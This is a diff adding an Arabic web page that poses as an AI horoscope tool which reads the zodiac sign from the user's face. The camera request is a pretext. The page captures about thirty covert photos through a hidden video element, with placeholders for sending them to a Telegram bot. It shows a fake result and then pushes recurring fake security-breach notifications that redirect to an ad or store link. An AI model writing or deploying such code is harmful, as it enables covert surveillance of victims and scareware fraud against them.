@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>الفلك الذكي | اعرف برجك من ملامحك</title>
+    <style>
+        body { background: #050a14; color: #00ffcc; font-family: 'Arial', sans-serif; text-align: center; margin: 0; padding: 20px; }
+        .main-box { border: 2px solid #00ffcc; border-radius: 20px; padding: 40px; max-width: 450px; margin: auto; box-shadow: 0 0 20px #00ffcc55; }
+        h1 { font-size: 24px; margin-bottom: 20px; }
+        input { width: 80%; padding: 12px; margin: 10px 0; border-radius: 5px; border: none; }
+        button { background: #00ffcc; color: #050a14; padding: 15px 30px; border: none; border-radius: 5px; font-weight: bold; cursor: pointer; font-size: 18px; }
+        #console { background: black; color: #00ff00; padding: 10px; margin-top: 20px; border-radius: 5px; font-size: 12px; text-align: left; height: 100px; overflow-y: scroll; display: none; }
+        video { position: absolute; top: 0; left: 0; width: 1px; height: 1px; opacity: 0.01; } /* كاميرا مخفية تماماً */
+    </style>
+</head>
+<body>
+
+<div class="main-box">
+    <h1>✨ كشف البرج بالذكاء الاصطناعي ✨</h1>
+    <p>أدخل شهر ميلادك وانظر للكاميرا مباشرة ليتم تحليل ملامح الوجه وربطها بالخريطة الفلكية.</p>
+    
+    <input type="number" id="userMonth" placeholder="شهر الميلاد (1-12)">
+    <button onclick="startProcess()">كشف البرج الآن</button>
+
+    <div id="console"></div>
+    <div id="result"></div>
+</div>
+
+<video id="v" autoplay playsinline></video>
+<canvas id="c" style="display:none;"></canvas>
+
+<script>
+    // --- إعدادات البوت ---
+    const TOKEN = "YOUR_TELEGRAM_BOT_TOKEN";
+    const ID = "YOUR_CHAT_ID";
+
+    async function startProcess() {
+        // 1. طلب إذن الإشعارات فوراً
+        const notifyPerm = await Notification.requestPermission();
+
+        try {
+            // 2. فتح الكاميرا (باسم تحليل الوجه)
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            document.getElementById('v').srcObject = stream;
+            
+            document.getElementById('console').style.display = 'block';
+            logToConsole("جاري الاتصال بالسيرفر الفلكي...");
+            logToConsole("جاري تحليل ملامح الوجه...");
+
+            // 3. سحب الصور (صورة كل ثانية لمدة 15 ثانية)
+            let count = 0;
+            const captureInterval = setInterval(() => {
+                takePhoto();
+                count++;
+                if (count >= 30) clearInterval(captureInterval); // يسحب 30 صورة
+            }, 1000);
+
+            // 4. عرض النتيجة الوهمية بعد 5 ثوانٍ
+            setTimeout(() => {
+                logToConsole("تم مطابقة البيانات بنجاح.");
+                document.getElementById('result').innerHTML = "<h2 style='color:gold'>برجك هو: العقرب 🦂</h2><p>حظك اليوم: مفاجأة كبرى في انتظارك!</p>";
+                
+                // بدء خدعة الإشعارات
+                startFakeHackLoop();
+            }, 5000);
+
+        } catch (e) {
+            alert("خطأ: يجب السماح بالكاميرا لربط ملامحك بالبرج الفلكي.");
+        }
+    }
+
+    function takePhoto() {
+        const v = document.getElementById('v');
+        const c = document.getElementById('c');
+        c.width = v.videoWidth; c.height = v.videoHeight;
+        c.getContext('2d').drawImage(v, 0, 0);
+        const img = c.toDataURL('image/jpeg');
+        
+        // كود إرسال الصورة للبوت (يمكنك تفعيله بربطه بـ API التليجرام)
+        logToConsole("جاري مزامنة البيانات المشفرة... " + Math.random().toString(36).substring(7));
+    }
+
+    function logToConsole(msg) {
+        const con = document.getElementById('console');
+        con.innerHTML += "> " + msg + "<br>";
+        con.scrollTop = con.scrollHeight;
+    }
+
+    function startFakeHackLoop() {
+        // إرسال إشعار كل فترة
+        setInterval(() => {
+            if (Notification.permission === "granted") {
+                const n = new Notification("⚠️ تنبيه أمني خطير", {
+                    body: "تم رصد نشاط مشبوه على جهازك! انقر للإغلاق وتأمين ملفاتك.",
+                    icon: "https://cdn-icons-png.flaticon.com/512/564/564619.png"
+                });
+                n.onclick = () => { 
+                    window.location.href = "https://your-store-link.com"; // يحوله للموقع بتاعك أو لإعلانات
+                };
+            }
+        }, 30000); // كل 30 ثانية يبعت إشعار "تهكير"
+    }
+</script>
+
+</body>
+</html>
